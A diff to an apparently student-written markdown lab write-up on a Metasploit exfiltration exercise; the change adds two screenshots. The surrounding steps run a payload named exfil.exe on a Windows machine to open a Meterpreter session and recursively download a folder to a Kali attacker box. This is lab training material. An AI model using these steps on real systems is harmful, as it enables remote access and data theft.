@@ -258,6 +258,9 @@ set ExitOnSession false
 
 exploit -j
 ```
+<img width="782" height="490" alt="image" src="https://github.com/user-attachments/assets/828fb914-42ed-4865-acc4-f9d6c1716c73" />
+
+
 3. Run the payload on window in order to start a session on Meterpreter 
 ```
 .\exfil.exe 
@@ -275,6 +278,8 @@ sessions -i 1
 # double backslashes because meterpreter interprets "\" as an escape character
 download -r C:\\temp\\archives /home/champuser/Desktop/
 ```
+<img width="780" height="328" alt="image" src="https://github.com/user-attachments/assets/66dcdfdd-f5ef-4210-93d3-a4b3af6fca17" />
+
 2. Verify on another terminal on kali that the files transferred to your Kali server 
 ```
 ls -la ~/Desktop/
